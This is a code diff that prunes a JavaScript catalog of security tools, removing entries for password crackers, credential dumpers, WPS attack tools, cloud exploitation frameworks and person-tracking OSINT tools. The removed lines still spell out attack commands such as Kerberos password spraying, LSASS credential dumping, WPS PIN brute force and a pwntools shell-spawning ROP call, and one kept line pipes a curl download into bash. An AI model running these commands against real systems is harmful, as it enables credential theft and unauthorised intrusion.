-      { flag: "-F", desc: "Load an etterfilter file" },
-    ],
-    links: "https://www.ettercap-project.org/",
-  },
-
-  {
     id: "arpwatch",
     name: "arpwatch",
     cat: "Network",
@@ -1214,147 +649,19 @@ export const CATALOG = [
   // ---------------------------------------------------------------------------
 
   {
-    id: "cewl",
-    name: "CeWL",
-    cat: "Passwords",
-    kind: "local",
-    desc: "Custom wordlist generator that spiders a website and extracts unique words for password cracking",
-    install: "sudo apt install -y cewl",
-    usage: [
-      "cewl https://example.com -w wordlist.txt",
-      "cewl https://example.com -d 3 -m 6",
-      "cewl https://example.com -e --email_file emails.txt",
-      "cewl https://example.com --with-numbers -w words.txt",
-      "cewl https://example.com -c -w counted.txt",
-    ],
-    flags: [
-      { flag: "-w", desc: "Output wordlist file" },
-      { flag: "-d", desc: "Depth to spider (default 2)" },
-      { flag: "-m", desc: "Minimum word length (default 3)" },
-      { flag: "-e", desc: "Include email addresses found" },
-      { flag: "--email_file", desc: "File to save extracted emails" },
-      { flag: "--with-numbers", desc: "Include words with numbers" },
-      { flag: "-c", desc: "Show word count alongside each word" },
-    ],
-    links: "https://github.com/digininja/CeWL",
-  },
-
-  {
-    id: "cupp",
-    name: "CUPP",
-    cat: "Passwords",
-    kind: "local",
-    desc: "Common User Passwords Profiler -- generate targeted wordlists based on personal information about a target",
-    install: "sudo apt install -y cupp",
-    usage: [
-      "cupp -i",
-      "cupp -w wordlist.txt",
-      "cupp -l",
-      "cupp -a",
-      "cupp -i -q",
-    ],
-    flags: [
-      { flag: "-i", desc: "Interactive mode -- answer questions to build a profile" },
-      { flag: "-w", desc: "Improve an existing wordlist with leet speak and more" },
-      { flag: "-l", desc: "Download default wordlists from repository" },
-      { flag: "-a", desc: "Parse default usernames and passwords from Alecto DB" },
-      { flag: "-q", desc: "Quiet mode" },
-    ],
-    links: "https://github.com/Mebus/cupp",
-  },
-
-  {
-    id: "mentalist",
-    name: "Mentalist",
-    cat: "Passwords",
-    kind: "local",
-    desc: "GUI-based wordlist generator for custom password dictionaries with rule chaining and mangling",
-    install: "pip install mentalist",
-    usage: [
-      "mentalist",
-      "# GUI: Base Words -> Add Case -> Add Append -> Generate",
-      "# GUI: Load a base wordlist -> chain transform rules",
-      "# GUI: Export as hashcat rules or direct wordlist",
-      "# GUI: Use date/year append and leet substitutions",
-    ],
-    flags: [
-      { flag: "Base Words", desc: "Starting wordlist or custom word set" },
-      { flag: "Case", desc: "Transform case: upper, lower, capitalize, toggle" },
-      { flag: "Substitution", desc: "Leet speak and custom character replacement" },
-      { flag: "Append/Prepend", desc: "Add strings, numbers, or special chars" },
-      { flag: "Generate", desc: "Output final wordlist or hashcat rules" },
-    ],
-    links: "https://github.com/sc0tfree/mentalist",
-  },
-
-  {
-    id: "ophcrack",
-    name: "Ophcrack",
-    cat: "Passwords",
-    kind: "local",
-    desc: "Windows password cracker using rainbow tables -- fast LM and NTLM hash cracking with GUI or CLI",
-    install: "sudo apt install -y ophcrack",
-    usage: [
-      "ophcrack",
-      "ophcrack -g -d /path/to/tables -t /path/to/tables",
-      "ophcrack -n 5 -f hashes.txt -t /path/to/tables",
-      "ophcrack -S /dev/sda1 -t /path/to/tables",
-      "ophcrack -f pwdump.txt -t tables/ -o cracked.txt",
-    ],
-    flags: [
-      { flag: "-g", desc: "Run in GUI mode" },
-      { flag: "-f", desc: "Input file with password hashes (pwdump format)" },
-      { flag: "-t", desc: "Path to rainbow tables directory" },
-      { flag: "-n", desc: "Number of threads" },
-      { flag: "-d", desc: "Table directory for searching" },
-      { flag: "-S", desc: "SAM file or partition to crack from" },
-      { flag: "-o", desc: "Output file for cracked passwords" },
-    ],
-    links: "https://ophcrack.sourceforge.io/",
-  },
-
-  {
-    id: "rainbowcrack",
-    name: "RainbowCrack",
-    cat: "Passwords",
-    kind: "local",
-    desc: "Hash cracker using rainbow table lookup -- generate and use time-memory tradeoff tables for fast cracking",
-    install: "sudo apt install -y rainbowcrack",
-    usage: [
-      "rtgen md5 loweralpha 1 7 0 3800 33554432 0",
-      "rtsort /path/to/tables/",
-      "rcrack /path/to/tables/ -h 5d41402abc4b2a76b9719d911017c592",
-      "rcrack /path/to/tables/ -l hashes.txt",
-      "rcrack /path/to/tables/ -f pwdump.txt",
-    ],
-    flags: [
-      { flag: "rtgen", desc: "Generate rainbow tables for a hash algorithm" },
-      { flag: "rtsort", desc: "Sort generated rainbow table files" },
-      { flag: "rcrack", desc: "Crack hashes using rainbow tables" },
-      { flag: "-h", desc: "Single hash to crack" },
-      { flag: "-l", desc: "File with list of hashes" },
-      { flag: "-f", desc: "pwdump format hash file" },
-    ],
-    links: "https://project-rainbowcrack.com/",
-  },
-
-  {
     id: "hashid",
     name: "hashID",
     cat: "Passwords",
     kind: "local",
-    desc: "Identify the type of a hash -- supports 220+ hash types and shows corresponding hashcat/john modes",
+    desc: "Identify the type of a hash -- supports 220+ hash types, so you know which algorithm a stored credential or file checksum uses",
     install: "pip install hashid",
     usage: [
       "hashid '5d41402abc4b2a76b9719d911017c592'",
-      "hashid -m '5d41402abc4b2a76b9719d911017c592'",
-      "hashid -j '$2a$12$LJ3m4ys...'",
+      "hashid -e '$2a$12$LJ3m4ys...'",
       "hashid -f hashes.txt",
-      "echo '5d41402abc4b2a76b9719d911017c592' | hashid -m -j",
+      "echo '5d41402abc4b2a76b9719d911017c592' | hashid",
     ],
     flags: [
-      { flag: "-m", desc: "Show corresponding hashcat mode" },
-      { flag: "-j", desc: "Show corresponding John the Ripper format" },
       { flag: "-f", desc: "Read hashes from a file" },
       { flag: "-e", desc: "Include extended hash types" },
       { flag: "-o", desc: "Write output to a file" },
@@ -1386,185 +693,6 @@ export const CATALOG = [
     links: "https://github.com/HashPals/Name-That-Hash",
   },
 
-  {
-    id: "crunch",
-    name: "crunch",
-    cat: "Passwords",
-    kind: "local",
-    desc: "Wordlist generator that creates password lists with specific character sets, patterns, and permutations",
-    install: "sudo apt install -y crunch",
-    usage: [
-      "crunch 8 8 -o wordlist.txt",
-      "crunch 6 8 abcdef123 -o custom.txt",
-      "crunch 8 8 -t @@@@%%%% -o pattern.txt",
-      "crunch 4 4 0123456789 | aircrack-ng -b AA:BB:CC:DD:EE:FF -w - capture.cap",
-      "crunch 6 6 -f /usr/share/crunch/charset.lst mixalpha-numeric -o mixed.txt",
-    ],
-    flags: [
-      { flag: "min max", desc: "Minimum and maximum length of passwords" },
-      { flag: "-o", desc: "Output file" },
-      { flag: "-t", desc: "Pattern: @ = lowercase, , = uppercase, % = numbers, ^ = symbols" },
-      { flag: "-f", desc: "Use a charset file" },
-      { flag: "-b", desc: "Maximum file size per output chunk" },
-      { flag: "-c", desc: "Maximum number of lines per output file" },
-    ],
-    links: "https://sourceforge.net/projects/crunch-wordlist/",
-  },
-
-  // ---------------------------------------------------------------------------
-  //  Post-exploitation
-  // ---------------------------------------------------------------------------
-
-  {
-    id: "winpeas",
-    name: "WinPEAS",
-    cat: "Post-ex",
-    kind: "local",
-    desc: "Windows Privilege Escalation Awesome Scripts -- enumerate misconfigurations for local privilege escalation",
-    install: "curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/winPEASany.exe -o winpeas.exe",
-    usage: [
-      ".\\winpeas.exe",
-      ".\\winpeas.exe fast",
-      ".\\winpeas.exe cmd",
-      ".\\winpeas.exe systeminfo userinfo",
-      ".\\winpeas.exe quiet servicesinfo",
-    ],
-    flags: [
-      { flag: "fast", desc: "Skip time-consuming checks" },
-      { flag: "cmd", desc: "Use cmd.exe instead of PowerShell" },
-      { flag: "systeminfo", desc: "Show system information only" },
-      { flag: "userinfo", desc: "Show user and group information" },
-      { flag: "servicesinfo", desc: "Show services and permissions" },
-      { flag: "quiet", desc: "Suppress banner and colors" },
-    ],
-    links: "https://github.com/carlospolop/PEASS-ng/tree/master/winPEAS",
-  },
-
-  {
-    id: "pspy",
-    name: "pspy",
-    cat: "Post-ex",
-    kind: "local",
-    desc: "Unprivileged Linux process snooping tool -- monitor processes and cron jobs without root",
-    install: "curl -L https://github.com/DominicBreuker/pspy/releases/latest/download/pspy64 -o pspy64 && chmod +x pspy64",
-    usage: [
-      "./pspy64",
-      "./pspy64 -p -i 1000",
-      "./pspy64 -f",
-      "./pspy64 -r /tmp -r /etc/cron.d",
-      "./pspy64 -c -i 500",
-    ],
-    flags: [
-      { flag: "-p", desc: "Print commands run by other users" },
-      { flag: "-f", desc: "Print file system events" },
-      { flag: "-i", desc: "Interval in milliseconds between scans" },
-      { flag: "-r", desc: "Directory to watch recursively for file events" },
-      { flag: "-c", desc: "Use color output" },
-    ],
-    links: "https://github.com/DominicBreuker/pspy",
-  },
-
-  {
-    id: "kerbrute",
-    name: "kerbrute",
-    cat: "Post-ex",
-    kind: "local",
-    desc: "Tool to brute-force and enumerate valid Active Directory accounts through Kerberos pre-authentication",
-    install: "go install github.com/ropnop/kerbrute@latest",
-    usage: [
-      "kerbrute userenum -d example.local --dc 10.0.0.5 usernames.txt",
-      "kerbrute passwordspray -d example.local --dc 10.0.0.5 users.txt 'Password123!'",
-      "kerbrute bruteuser -d example.local --dc 10.0.0.5 passwords.txt administrator",
-      "kerbrute userenum -d example.local --dc 10.0.0.5 -t 20 users.txt",
-      "kerbrute bruteforce -d example.local --dc 10.0.0.5 combos.txt",
-    ],
-    flags: [
-      { flag: "userenum", desc: "Enumerate valid usernames via Kerberos" },
-      { flag: "passwordspray", desc: "Spray a password against a list of users" },
-      { flag: "bruteuser", desc: "Brute-force a single user with a password list" },
-      { flag: "bruteforce", desc: "Brute-force with user:password combos" },
-      { flag: "-d", desc: "Target domain" },
-      { flag: "--dc", desc: "Domain controller IP" },
-      { flag: "-t", desc: "Number of threads (default 10)" },
-    ],
-    links: "https://github.com/ropnop/kerbrute",
-  },
-
-  {
-    id: "lazagne",
-    name: "LaZagne",
-    cat: "Post-ex",
-    kind: "local",
-    desc: "Retrieve passwords stored on a local machine from browsers, mail clients, databases, WiFi, and more",
-    install: "pip install lazagne",
-    usage: [
-      "lazagne all",
-      "lazagne browsers",
-      "lazagne wifi",
-      "lazagne all -oJ",
-      "lazagne all -quiet -oA",
-    ],
-    flags: [
-      { flag: "all", desc: "Search for all supported credentials" },
-      { flag: "browsers", desc: "Search browser stored passwords only" },
-      { flag: "wifi", desc: "Search WiFi stored passwords only" },
-      { flag: "-oJ", desc: "Output results as JSON" },
-      { flag: "-oA", desc: "Output in all formats" },
-      { flag: "-quiet", desc: "Suppress banner and verbose output" },
-    ],
-    links: "https://github.com/AlessandroZ/LaZagne",
-  },
-
-  {
-    id: "pypykatz",
-    name: "pypykatz",
-    cat: "Post-ex",
-    kind: "local",
-    desc: "Python implementation of mimikatz -- extract credentials from LSASS dumps, registry hives, and more",
-    install: "pipx install pypykatz",
-    usage: [
-      "pypykatz lsa minidump lsass.dmp",
-      "pypykatz registry --sam SAM --security SECURITY --system SYSTEM",
-      "pypykatz lsa minidump lsass.dmp -o creds.txt",
-      "pypykatz dpapi prekey password -S <SID> 'Password123!'",
-      "pypykatz live lsa",
-    ],
-    flags: [
-      { flag: "lsa minidump", desc: "Parse an LSASS minidump file" },
-      { flag: "registry", desc: "Parse registry hive files (SAM, SYSTEM, SECURITY)" },
-      { flag: "live lsa", desc: "Dump credentials from live system (requires admin)" },
-      { flag: "-o", desc: "Output file for extracted credentials" },
-      { flag: "dpapi", desc: "DPAPI blob decryption" },
-      { flag: "--sam", desc: "Path to SAM registry hive" },
-    ],
-    links: "https://github.com/skelsec/pypykatz",
-  },
-
-  {
-    id: "seatbelt",
-    name: "Seatbelt",
-    cat: "Post-ex",
-    kind: "local",
-    desc: "C# security audit tool for Windows hosts -- enumerate system data, user data, and misconfigured settings",
-    install: "curl -L https://github.com/GhostPack/Seatbelt/releases/latest/download/Seatbelt.exe -o Seatbelt.exe",
-    usage: [
-      ".\\Seatbelt.exe -group=all",
-      ".\\Seatbelt.exe -group=system",
-      ".\\Seatbelt.exe -group=user",
-      ".\\Seatbelt.exe -group=misc -outputfile=results.txt",
-      ".\\Seatbelt.exe InterestingFiles CredEnum TokenPrivileges",
-    ],
-    flags: [
-      { flag: "-group=all", desc: "Run all enumeration commands" },
-      { flag: "-group=system", desc: "Run system enumeration commands" },
-      { flag: "-group=user", desc: "Run user-level enumeration commands" },
-      { flag: "-outputfile", desc: "Write output to a file" },
-      { flag: "-q", desc: "Quiet mode, suppress banner" },
-      { flag: "CredEnum", desc: "Enumerate Windows Credential Manager" },
-    ],
-    links: "https://github.com/GhostPack/Seatbelt",
-  },
-
   // ---------------------------------------------------------------------------
   //  Wireless
   // ---------------------------------------------------------------------------
@@ -1592,83 +720,6 @@ export const CATALOG = [
       { flag: "--daemonize", desc: "Run as a background daemon" },
     ],
     links: "https://www.kismetwireless.net/",
-  },
-
-  {
-    id: "bully",
-    name: "Bully",
-    cat: "Wireless",
-    kind: "local",
-    desc: "WPS brute-force attack tool -- cracks the WPS pin to recover the WPA/WPA2 passphrase",
-    install: "sudo apt install -y bully",
-    usage: [
-      "bully wlan0mon -b AA:BB:CC:DD:EE:FF -c 6",
-      "bully wlan0mon -b AA:BB:CC:DD:EE:FF -c 6 -S",
-      "bully wlan0mon -b AA:BB:CC:DD:EE:FF -p 12345670",
-      "bully wlan0mon -b AA:BB:CC:DD:EE:FF -c 6 -l 3",
-      "bully wlan0mon -b AA:BB:CC:DD:EE:FF -d -v 3",
-    ],
-    flags: [
-      { flag: "-b", desc: "Target BSSID (MAC address of AP)" },
-      { flag: "-c", desc: "Channel number" },
-      { flag: "-S", desc: "Use small DH keys for speed" },
-      { flag: "-p", desc: "Starting pin number" },
-      { flag: "-l", desc: "Lock delay in seconds between attempts" },
-      { flag: "-d", desc: "Debug mode" },
-      { flag: "-v", desc: "Verbosity level (1-3)" },
-    ],
-    links: "https://github.com/aanarchyy/bully",
-  },
-
-  {
-    id: "reaver",
-    name: "Reaver",
-    cat: "Wireless",
-    kind: "local",
-    desc: "WPS attack tool to recover WPA/WPA2 passphrases by brute-forcing the WPS registrar PIN",
-    install: "sudo apt install -y reaver",
-    usage: [
-      "reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -vv",
-      "reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -c 6 -vv",
-      "reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -K",
-      "reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -p 12345670",
-      "reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -d 2 -l 5",
-    ],
-    flags: [
-      { flag: "-i", desc: "Monitor-mode interface" },
-      { flag: "-b", desc: "Target BSSID" },
-      { flag: "-c", desc: "Channel number" },
-      { flag: "-vv", desc: "Verbose output" },
-      { flag: "-K", desc: "Use PixieWPS offline attack" },
-      { flag: "-p", desc: "Starting PIN" },
-      { flag: "-d", desc: "Delay between attempts (seconds)" },
-      { flag: "-l", desc: "Lock delay when AP locks WPS" },
-    ],
-    links: "https://github.com/t6x/reaver-wps-fork-t6x",
-  },
-
-  {
-    id: "fluxion",
-    name: "Fluxion",
-    cat: "Wireless",
-    kind: "local",
-    desc: "Security auditing tool for wireless networks -- social-engineering-based WPA handshake recovery",
-    install: "git clone https://github.com/FluxionNetwork/fluxion.git && cd fluxion && sudo ./fluxion.sh -i",
-    usage: [
-      "sudo ./fluxion.sh",
-      "sudo ./fluxion.sh -l en",
-      "sudo ./fluxion.sh -e wlan0",
-      "# Interactive: select attack -> captive portal -> choose AP",
-      "# Interactive: deauth target -> capture handshake -> serve portal",
-    ],
-    flags: [
-      { flag: "-i", desc: "Install dependencies" },
-      { flag: "-l", desc: "Language (en, es, de, fr, etc.)" },
-      { flag: "-e", desc: "Select wireless interface" },
-      { flag: "-v", desc: "Show script version" },
-      { flag: "-d", desc: "Debug mode" },
-    ],
-    links: "https://github.com/FluxionNetwork/fluxion",
   },
 
   // ---------------------------------------------------------------------------
@@ -1749,30 +800,6 @@ export const CATALOG = [
       { flag: "-xf", desc: "Extraction output filename" },
     ],
     links: "https://steghide.sourceforge.net/",
-  },
-
-  {
-    id: "stegseek",
-    name: "stegseek",
-    cat: "Forensics",
-    kind: "local",
-    desc: "Lightning-fast steghide cracker -- brute-force steghide passphrases at thousands of attempts per second",
-    install: "sudo apt install -y stegseek",
-    usage: [
-      "stegseek stego.jpg wordlist.txt",
-      "stegseek --seed stego.jpg",
-      "stegseek stego.jpg rockyou.txt -xf extracted.txt",
-      "stegseek --crack stego.jpg wordlist.txt",
-      "stegseek -t 4 stego.jpg wordlist.txt",
-    ],
-    flags: [
-      { flag: "--crack", desc: "Crack the passphrase using a wordlist" },
-      { flag: "--seed", desc: "Detect if file has steghide data (no cracking)" },
-      { flag: "-xf", desc: "Output file for extracted data" },
-      { flag: "-t", desc: "Number of threads" },
-      { flag: "-sf", desc: "Stego file to attack" },
-    ],
-    links: "https://github.com/RickdeJager/stegseek",
   },
 
   {
@@ -1956,31 +983,6 @@ export const CATALOG = [
   },
 
   {
-    id: "objection",
-    name: "objection",
-    cat: "Mobile",
-    kind: "local",
-    desc: "Runtime mobile exploration toolkit powered by Frida -- bypass SSL pinning, dump keychain, explore filesystems",
-    install: "pipx install objection",
-    usage: [
-      "objection -g com.example.app explore",
-      "objection -g com.example.app explore --startup-command 'android sslpinning disable'",
-      "objection patchapk -s app.apk",
-      "# In console: android sslpinning disable",
-      "# In console: android hooking list classes",
-    ],
-    flags: [
-      { flag: "-g", desc: "Target app package name or PID" },
-      { flag: "explore", desc: "Start interactive exploration session" },
-      { flag: "--startup-command", desc: "Run a command immediately on attach" },
-      { flag: "patchapk", desc: "Patch an APK to include Frida gadget" },
-      { flag: "-s", desc: "Source APK file to patch" },
-      { flag: "-N", desc: "Connect to a network Frida server" },
-    ],
-    links: "https://github.com/sensepost/objection",
-  },
-
-  {
     id: "drozer",
     name: "drozer",
     cat: "Mobile",
@@ -2083,81 +1085,6 @@ export const CATALOG = [
       { flag: "--report-dir", desc: "Output directory for HTML report" },
     ],
     links: "https://github.com/nccgroup/ScoutSuite",
-  },
-
-  {
-    id: "pacu",
-    name: "Pacu",
-    cat: "Cloud",
-    kind: "local",
-    desc: "AWS exploitation framework for offensive security testing -- enumeration, escalation, and post-exploitation",
-    install: "pipx install pacu",
-    usage: [
-      "pacu",
-      "# In console: set_keys -> run iam__enum_permissions",
-      "# In console: run iam__privesc_scan",
-      "# In console: run ec2__enum",
-      "# In console: run s3__download_bucket -b bucket-name",
-    ],
-    flags: [
-      { flag: "set_keys", desc: "Configure AWS access key and secret" },
-      { flag: "run", desc: "Execute a Pacu module" },
-      { flag: "iam__enum_permissions", desc: "Enumerate IAM permissions for current user" },
-      { flag: "iam__privesc_scan", desc: "Scan for privilege escalation paths" },
-      { flag: "ec2__enum", desc: "Enumerate EC2 instances and security groups" },
-      { flag: "s3__download_bucket", desc: "Download contents of an S3 bucket" },
-    ],
-    links: "https://github.com/RhinoSecurityLabs/pacu",
-  },
-
-  {
-    id: "enumerate-iam",
-    name: "enumerate-iam",
-    cat: "Cloud",
-    kind: "local",
-    desc: "Enumerate AWS IAM permissions for a given set of credentials by brute-forcing API calls",
-    install: "pip install enumerate-iam",
-    usage: [
-      "enumerate-iam --access-key AKIAIOSFODNN7EXAMPLE --secret-key wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY",
-      "enumerate-iam --access-key AKIA... --secret-key wJal... --session-token FwoG...",
-      "enumerate-iam --access-key AKIA... --secret-key wJal... --region us-east-1",
-      "enumerate-iam --access-key AKIA... --secret-key wJal... 2>&1 | tee results.txt",
-      "enumerate-iam --profile my-profile",
-    ],
-    flags: [
-      { flag: "--access-key", desc: "AWS access key ID" },
-      { flag: "--secret-key", desc: "AWS secret access key" },
-      { flag: "--session-token", desc: "AWS session token (for temporary credentials)" },
-      { flag: "--region", desc: "AWS region to test against" },
-      { flag: "--profile", desc: "AWS CLI profile to use" },
-    ],
-    links: "https://github.com/andresriancho/enumerate-iam",
-  },
-
-  {
-    id: "cloudfox",
-    name: "CloudFox",
-    cat: "Cloud",
-    kind: "local",
-    desc: "Find exploitable attack paths in cloud infrastructure -- AWS and Azure permission and resource enumeration",
-    install: "go install github.com/BishopFox/cloudfox@latest",
-    usage: [
-      "cloudfox aws --profile my-profile all-checks",
-      "cloudfox aws permissions",
-      "cloudfox aws instances -o csv",
-      "cloudfox aws env-vars",
-      "cloudfox aws iam-simulator --principal arn:aws:iam::123456789:user/dev",
-    ],
-    flags: [
-      { flag: "aws", desc: "Target AWS environment" },
-      { flag: "--profile", desc: "AWS profile to use" },
-      { flag: "all-checks", desc: "Run all enumeration modules" },
-      { flag: "permissions", desc: "Enumerate IAM permissions" },
-      { flag: "instances", desc: "List EC2 instances with metadata" },
-      { flag: "env-vars", desc: "Extract environment variables from Lambda/ECS" },
-      { flag: "-o", desc: "Output format: table, csv, json" },
-    ],
-    links: "https://github.com/BishopFox/cloudfox",
   },
 
   {
@@ -2502,110 +1429,8 @@ export const CATALOG = [
   },
 
   // ---------------------------------------------------------------------------
-  //  Anonymity (expanded)
-  // ---------------------------------------------------------------------------
-
-  {
-    id: "torsocks",
-    name: "torsocks",
-    cat: "Anonymity",
-    kind: "local",
-    desc: "Route any application's traffic through the Tor network transparently using LD_PRELOAD",
-    install: "sudo apt install -y torsocks",
-    usage: [
-      "torsocks curl https://check.torproject.org",
-      "torsocks wget https://example.onion/page",
-      "torsocks ssh user@example.onion",
-      "torsocks nmap -sT -Pn example.onion",
-      "source torsocks on",
-    ],
-    flags: [
-      { flag: "on/off", desc: "Enable/disable torsocks shell-wide (via source)" },
-      { flag: "-i", desc: "Isolate the circuit (new Tor identity)" },
-      { flag: "-d", desc: "Enable debug output" },
-      { flag: "-p", desc: "SOCKS port to use (default 9050)" },
-      { flag: "-a", desc: "SOCKS address to use (default 127.0.0.1)" },
-    ],
-    links: "https://github.com/dgoulet/torsocks",
-  },
-
-  {
-    id: "anonsurf",
-    name: "Anonsurf",
-    cat: "Anonymity",
-    kind: "local",
-    desc: "System-wide Tor tunnel that routes all traffic through the Tor network -- IP anonymization for all apps",
-    install: "git clone https://github.com/Und3rf10w/kali-anonsurf.git && cd kali-anonsurf && sudo ./installer.sh",
-    usage: [
-      "sudo anonsurf start",
-      "sudo anonsurf stop",
-      "sudo anonsurf status",
-      "sudo anonsurf change",
-      "sudo anonsurf myip",
-    ],
-    flags: [
-      { flag: "start", desc: "Start the anonymous surfing mode" },
-      { flag: "stop", desc: "Stop and restore normal networking" },
-      { flag: "status", desc: "Check if anonsurf is running" },
-      { flag: "change", desc: "Restart Tor to get a new identity/IP" },
-      { flag: "myip", desc: "Show your current external IP address" },
-    ],
-    links: "https://github.com/Und3rf10w/kali-anonsurf",
-  },
-
-  // ---------------------------------------------------------------------------
   //  OSINT (new category)
   // ---------------------------------------------------------------------------
-
-  {
-    id: "sherlock",
-    name: "Sherlock",
-    cat: "OSINT",
-    kind: "local",
-    desc: "Hunt usernames across 400+ social networks and websites to find accounts belonging to a target",
-    install: "pip install sherlock-project",
-    usage: [
-      "sherlock username",
-      "sherlock user1 user2 user3",
-      "sherlock username --timeout 10",
-      "sherlock username -o results.txt",
-      "sherlock username --site twitter instagram github",
-    ],
-    flags: [
-      { flag: "--timeout", desc: "Timeout per request in seconds (default 60)" },
-      { flag: "-o", desc: "Output file for results" },
-      { flag: "--site", desc: "Limit search to specific sites" },
-      { flag: "--print-found", desc: "Only print sites where user was found" },
-      { flag: "--csv", desc: "Output as CSV" },
-      { flag: "--json", desc: "Output as JSON" },
-    ],
-    links: "https://github.com/sherlock-project/sherlock",
-  },
-
-  {
-    id: "maigret",
-    name: "Maigret",
-    cat: "OSINT",
-    kind: "local",
-    desc: "Collect person's accounts from 2500+ sites by username -- advanced Sherlock fork with more features",
-    install: "pipx install maigret",
-    usage: [
-      "maigret username",
-      "maigret username --all-sites",
-      "maigret username -a -HP",
-      "maigret username --pdf report.pdf",
-      "maigret user1 user2 -o results/",
-    ],
-    flags: [
-      { flag: "--all-sites", desc: "Check all 2500+ sites (slower but thorough)" },
-      { flag: "-a", desc: "Use all available methods including API lookups" },
-      { flag: "-HP", desc: "Generate HTML and PDF reports" },
-      { flag: "--pdf", desc: "Generate a PDF report" },
-      { flag: "-o", desc: "Output directory" },
-      { flag: "--timeout", desc: "Request timeout in seconds" },
-    ],
-    links: "https://github.com/soxoj/maigret",
-  },
 
   {
     id: "maltego",
@@ -2629,55 +1454,6 @@ export const CATALOG = [
       { flag: "Import", desc: "Load entities from CSV" },
     ],
     links: "https://www.maltego.com/",
-  },
-
-  {
-    id: "phoneinfoga",
-    name: "PhoneInfoga",
-    cat: "OSINT",
-    kind: "local",
-    desc: "Phone number OSINT tool -- scan phone numbers for carrier, location, social media, and reputation data",
-    install: "go install github.com/sundowndev/phoneinfoga/v2/cmd/phoneinfoga@latest",
-    usage: [
-      "phoneinfoga scan -n +1234567890",
-      "phoneinfoga scan -n '+1 234 567 890'",
-      "phoneinfoga serve -p 8080",
-      "phoneinfoga scan -n +1234567890 --scanner local,numverify",
-      "phoneinfoga scan -n +1234567890 -o json",
-    ],
-    flags: [
-      { flag: "scan", desc: "Scan a phone number" },
-      { flag: "-n", desc: "Phone number to scan (E.164 format)" },
-      { flag: "serve", desc: "Start the web interface" },
-      { flag: "-p", desc: "Port for web interface (default 5000)" },
-      { flag: "--scanner", desc: "Specific scanners to use" },
-      { flag: "-o", desc: "Output format: human, json" },
-    ],
-    links: "https://github.com/sundowndev/phoneinfoga",
-  },
-
-  {
-    id: "holehe",
-    name: "holehe",
-    cat: "OSINT",
-    kind: "local",
-    desc: "Check if an email is used on 120+ sites -- email to registered accounts OSINT without any API keys",
-    install: "pip install holehe",
-    usage: [
-      "holehe test@example.com",
-      "holehe test@example.com --only-used",
-      "holehe test@example.com -NP",
-      "holehe test@example.com --csv output.csv",
-      "holehe test@example.com --timeout 15",
-    ],
-    flags: [
-      { flag: "--only-used", desc: "Only show sites where email is registered" },
-      { flag: "-NP", desc: "Do not print the banner" },
-      { flag: "--csv", desc: "Export results to a CSV file" },
-      { flag: "--timeout", desc: "Request timeout in seconds (default 10)" },
-      { flag: "-T", desc: "Number of threads" },
-    ],
-    links: "https://github.com/megadose/holehe",
   },
 
   // ---------------------------------------------------------------------------
@@ -2739,7 +1515,7 @@ export const CATALOG = [
     name: "GDB + GEF",
     cat: "Reverse Engineering",
     kind: "local",
-    desc: "GNU Debugger with GEF extension -- enhanced debugging for exploit development and reverse engineering",
+    desc: "GNU Debugger with GEF extension -- enhanced debugging for reverse engineering and crash analysis",
     install: "sudo apt install -y gdb && bash -c \"$(curl -fsSL https://gef.blah.cat/sh)\"",
     usage: [
       "gdb ./binary",
@@ -2757,31 +1533,6 @@ export const CATALOG = [
       { flag: "heap", desc: "GEF: inspect heap structures" },
     ],
     links: "https://github.com/hugsy/gef",
-  },
-
-  {
-    id: "pwntools",
-    name: "pwntools",
-    cat: "Reverse Engineering",
-    kind: "local",
-    desc: "CTF framework and exploit development library for Python -- easy process/network interaction and ROP chain building",
-    install: "pip install pwntools",
-    usage: [
-      "python3 -c \"from pwn import *; p = process('./vuln'); p.sendline(b'A'*64); p.interactive()\"",
-      "python3 -c \"from pwn import *; r = remote('host', 1337); r.recvuntil(b'>'); r.sendline(b'payload')\"",
-      "python3 -c \"from pwn import *; elf = ELF('./binary'); print(hex(elf.symbols['main']))\"",
-      "python3 -c \"from pwn import *; rop = ROP('./binary'); rop.call('system', [next(rop.search(b'/bin/sh'))])\"",
-      "python3 -c \"from pwn import *; print(cyclic(100))\"",
-    ],
-    flags: [
-      { flag: "process()", desc: "Interact with a local process" },
-      { flag: "remote()", desc: "Connect to a remote service" },
-      { flag: "ELF()", desc: "Parse ELF binary for symbols and gadgets" },
-      { flag: "ROP()", desc: "Build ROP chains automatically" },
-      { flag: "cyclic()", desc: "Generate cyclic patterns for overflow offset" },
-      { flag: "shellcraft", desc: "Generate shellcode for various architectures" },
-    ],
-    links: "https://docs.pwntools.com/",
   },
 
   // ---------------------------------------------------------------------------
@@ -2824,16 +1575,12 @@ export const CATALOG = [
       "wpscan --url https://example.com --enumerate p,t,u",
       "wpscan --url https://example.com --api-token YOUR_TOKEN",
       "wpscan --url https://example.com --enumerate vp --plugins-detection aggressive",
-      "wpscan --url https://example.com -U users.txt -P passwords.txt",
     ],
     flags: [
       { flag: "--url", desc: "Target WordPress URL" },
       { flag: "--enumerate", desc: "Enumerate: p=plugins, t=themes, u=users, vp=vulnerable plugins" },
       { flag: "--api-token", desc: "WPVulnDB API token for vulnerability data" },
       { flag: "--plugins-detection", desc: "Detection mode: passive, aggressive, mixed" },
-      { flag: "-U", desc: "Username list for brute-force" },
-      { flag: "-P", desc: "Password list for brute-force" },
-      { flag: "--stealthy", desc: "Use random user-agent and passive detection" },
     ],
     links: "https://wpscan.com/",
   },
@@ -2865,58 +1612,9 @@ export const CATALOG = [
     links: "https://github.com/haccer/subjack",
   },
 
-  {
-    id: "whatwaf-tool",
-    name: "WhatWaf",
-    cat: "Vulnerability Scanning",
-    kind: "local",
-    desc: "Detect and bypass web application firewalls by identifying the WAF product and finding tamper scripts",
-    install: "pip install whatwaf",
-    usage: [
-      "whatwaf -u 'https://example.com/page?id=1'",
-      "whatwaf -u 'https://example.com' --ra",
-      "whatwaf -u 'https://example.com/page?id=1' --tamper all",
-      "whatwaf -l urls.txt",
-      "whatwaf -u 'https://example.com' -p 'q=FUZZ' --verbose",
-    ],
-    flags: [
-      { flag: "-u", desc: "Target URL" },
-      { flag: "-l", desc: "File containing list of URLs" },
-      { flag: "--ra", desc: "Use random user-agent" },
-      { flag: "--tamper", desc: "Tamper scripts to try (all, or specific names)" },
-      { flag: "-p", desc: "POST data with FUZZ placeholder" },
